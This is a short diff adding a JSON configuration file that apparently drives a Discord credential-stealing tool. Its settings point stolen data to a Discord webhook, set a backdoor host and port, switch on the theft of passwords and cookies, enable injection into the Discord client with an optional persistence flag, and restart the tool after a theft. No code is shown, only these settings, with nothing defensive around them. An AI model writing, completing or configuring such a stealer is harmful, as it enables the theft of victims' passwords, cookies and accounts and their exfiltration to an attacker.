@@ -1,0 +1,11 @@
+{
+    "webhook_url": "https://discord.com/api/webhooks/TU_WEBHOOK",
+    "backdoor_host": "127.0.0.1",
+    "backdoor_port": 8080,
+    "include_passwords": true,
+    "include_cookies": true,
+    "inject_into_discord": true,
+    "persistent_inject": false,
+    "max_guilds": 200,
+    "restart_after_stolen": 5.0
+}
